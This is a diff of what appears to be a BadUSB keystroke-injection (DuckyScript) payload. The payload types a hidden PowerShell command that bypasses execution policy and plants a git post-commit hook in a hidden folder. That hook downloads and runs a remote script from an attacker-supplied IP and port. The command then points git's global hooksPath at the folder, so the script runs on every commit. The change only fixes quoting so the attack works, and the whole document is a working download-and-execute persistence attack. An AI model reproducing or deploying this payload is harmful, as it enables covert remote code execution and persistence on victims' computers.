@@ -3,10 +3,11 @@ DELAY 1800
 GUI r
 DELAY 700
 STRING powershell -w hidden -nop -ep bypass -c "$d=$env:USERPROFILE+'\.gh';New-Item $d -ItemType
-STRING  Directory -Force|Out-Null;$h=$d+'\post-commit';'#!/bin/sh'|Set-Content $h -Force;('powershell
-STRING  -w hidden -nop -ep bypass -c IEX((New-Object
-STRING  Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))')|Add-Content $h;git config
-STRING  --global core.hooksPath $d;try{& git update-index --chmod=+x $h 2>$null}catch{};if(Test-Path
-STRING  ($env:ProgramFiles+'\Git\bin\bash.exe')){& ($env:ProgramFiles+'\Git\bin\bash.exe') -c ('chmod
-STRING  +x "'+($h -replace '\\','/')+'"') 2>$null}"
+STRING  Directory -Force|Out-Null;$h=$d+'\post-commit';'#!/bin/sh'|Set-Content $h
+STRING  -Force;$u='http://#IP#:#PORT#/s.ps1';$l='powershell -w hidden -nop -ep bypass -c
+STRING  '+[char]34+'IEX((New-Object
+STRING  Net.WebClient).DownloadString('+[char]39+$u+[char]39+'))'+[char]34;$l|Add-Content $h;git
+STRING  config --global core.hooksPath $d;try{& git update-index --chmod=+x $h
+STRING  2>$null}catch{};if(Test-Path ($env:ProgramFiles+'\Git\bin\bash.exe')){&
+STRING  ($env:ProgramFiles+'\Git\bin\bash.exe') -c ('chmod +x "'+($h -replace '\\','/')+'"') 2>$null}"
 ENTER
